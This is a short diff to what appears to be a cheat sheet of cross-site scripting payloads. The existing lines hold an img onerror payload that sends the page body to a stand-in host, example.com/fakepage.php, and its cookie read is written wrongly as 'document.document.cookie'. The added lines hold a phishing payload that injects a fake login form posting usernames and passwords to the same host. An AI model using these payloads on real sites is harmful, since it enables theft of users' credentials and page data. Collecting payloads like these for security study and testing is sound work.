@@ -57,3 +57,5 @@ buffer=";
 * Stealing the critical information
 <img src="empty.gif" onerror="var mycookie=document.document.cookie;
 new Image().src=`https://example.com/fakepage.php?output=${document.body.innerHTML}`;"/>
+* Phishing attack - data from fake form
+encodeURIComponent(`<h3>Please login to proceed</h3> <form action=http://example.com/fakepage.php>Username:<br><input type="username" name="username"></br><input type="password" name="password"></br><br><input type="submit" value="Login"></br>')
